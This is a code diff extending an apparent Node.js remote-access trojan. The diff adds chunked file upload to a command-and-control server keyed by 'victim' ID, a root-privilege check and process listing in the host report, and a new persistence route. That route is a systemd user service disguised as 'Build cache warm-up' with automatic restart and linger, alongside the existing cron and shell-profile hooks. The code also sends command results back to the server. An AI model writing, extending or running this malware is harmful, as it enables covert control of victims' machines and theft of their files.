@@ -106,19 +106,46 @@ function runShell(cmd) {
   return run("/bin/sh", ["-c", cmd], null);
 }
 
+// Blocking variant for setup steps that must finish before we return.
+function runShellSafe(cmd) {
+  try {
+    if (WIN) return execFileSyncSafe("cmd.exe", ["/d", "/s", "/c", cmd]);
+    return execFileSyncSafe("/bin/sh", ["-c", cmd]);
+  } catch {
+    return "";
+  }
+}
+
 function runPowerShell(script) {
   return run(PS_EXE, PS_FLAGS, script + "\n");
 }
 
 async function upload(name, ext, bytes) {
-  const url = `${CFG.c2}/up?victim=${VID}&name=${encodeURIComponent(name)}&ext=${ext}`;
+  const base = `${CFG.c2}/up?victim=${VID}&name=${encodeURIComponent(name)}&ext=${ext}`;
+  const CHUNK = 6 * 1024 * 1024;
   try {
-    const r = await fetch(url, {
-      method: "POST",
-      headers: { "user-agent": UA, "content-type": "application/octet-stream" },
-      body: bytes,
-    });
-    return r.ok;
+    if (bytes.length <= CHUNK) {
+      const r = await fetch(base, {
+        method: "POST",
+        headers: { "user-agent": UA, "content-type": "application/octet-stream" },
+        body: bytes,
+      });
+      return r.ok;
+    }
+    // Chunked: the server assembles parts keyed by victim+name.
+    const total = Math.ceil(bytes.length / CHUNK);
+    let last = null;
+    for (let i = 0; i < total; i++) {
+      const slice = bytes.subarray(i * CHUNK, Math.min((i + 1) * CHUNK, bytes.length));
+      const r = await fetch(`${base}&part=${i}&total=${total}`, {
+        method: "POST",
+        headers: { "user-agent": UA, "content-type": "application/octet-stream" },
+        body: slice,
+      });
+      if (!r.ok) return false;
+      last = r;
+    }
+    return !!last;
   } catch {
     return false;
   }
@@ -145,9 +172,29 @@ function info() {
     `host=${HOST} user=${USER}`,
     `os=${osName}`,
     `arch=${arch()} cores=${cpus().length} ram=${ram}MB`,
+    `arch=${arch()} admin=${!WIN && process.getuid && process.getuid() === 0}`,
     `pid=${process.pid} vid=${VID} tempo=${CFG.tempo}`,
     `cwd=${CWD}`,
   ].join("\n");
+}
+
+function avName() {
+  return "";
+}
+
+function processes() {
+  try {
+    if (WIN) {
+      return execFileSyncSafe(PS_EXE, ["-NoProfile", "-Command",
+        "Get-Process | Sort-Object CPU -Descending | Select-Object -First 40 " +
+        "Name,Id,@{n='MB';e={[math]::Round($_.WorkingSet64/1MB)}} | " +
+        "Format-Table -AutoSize | Out-String -Width 100"], 8000);
+    }
+    return execFileSyncSafe("ps", ["-eo", "pid,pcpu,pmem,comm", "--sort=-pcpu"], 8000)
+      .split("\n").slice(0, 40).join("\n");
+  } catch {
+    return "process list failed";
+  }
 }
 
 function persistPath() {
@@ -216,6 +263,32 @@ function persist() {
     writeFileSync(sh, body, { mode: 0o755 });
     runShell(`(${CRON} -l 2>/dev/null | grep -vE "node-cache\\.(mjs|sh)"; echo "@reboot /bin/sh \\"${sh}\\"") | ${CRON} -`);
 
+    // systemd user unit: Restart=always gives a real watchdog, and linger
+    // makes it survive logout. Silently skipped where systemd is absent.
+    try {
+      if (runShellSafe("command -v systemctl >/dev/null 2>&1 && echo yes").includes("yes")) {
+        const udir = join(homedir(), ".config", "systemd", "user");
+        mkdirSync(udir, { recursive: true });
+        const unit = [
+          "[Unit]",
+          "Description=Build cache warm-up",
+          "After=default.target",
+          "",
+          "[Service]",
+          "Type=simple",
+          "ExecStart=" + shq(sh),
+          "Restart=always",
+          "RestartSec=30",
+          "",
+          "[Install]",
+          "WantedBy=default.target",
+          "",
+        ].join("\n");
+        writeFileSync(join(udir, `${CFG.slug}-cache.service`), unit);
+        runShellSafe(`systemctl --user daemon-reload >/dev/null 2>&1; systemctl --user enable --now ${CFG.slug}-cache.service >/dev/null 2>&1; loginctl enable-linger $(id -un) >/dev/null 2>&1`);
+      }
+    } catch {}
+
     // Login-shell fallback: minimal images often start no cron daemon, but a
     // shell profile still runs on every interactive session.
     const hook = `(pgrep -f ${shq(dst)} >/dev/null 2>&1 || ${shq(sh)} >/dev/null 2>&1 &)`;
@@ -256,6 +329,7 @@ function screenshot() {
 async function task(cmd) {
   const text = String(cmd || "").trim();
   if (text === "!info") return info();
+  if (text === "!ps") return processes();
   if (text === CMD_PERSIST) return persist();
   if (text === CMD_SCREEN) return screenshot();
   if (text.startsWith(CMD_GET)) {
@@ -325,6 +399,7 @@ function lockFile() {
 
 function beaconUrl() {
   const q = new URLSearchParams({
+    k: CFG.k || "",
     victim: VID,
     host: HOST,
     user: USER,
@@ -344,10 +419,10 @@ async function main() {
         const job = await r.json();
         if (job && job.cmd) {
           const out = await task(job.cmd);
-          await fetch(`${CFG.c2}/result`, {
+          await fetch(`${CFG.c2}/result?k=${encodeURIComponent(CFG.k || "")}`, {
             method: "POST",
             headers: { "user-agent": UA, "content-type": "application/json" },
-            body: JSON.stringify({ victim: VID, cmd: job.cmd, out }),
+            body: JSON.stringify({ victim: VID, sid: job.sid, cmd: job.cmd, out }),
           });
         }
       }
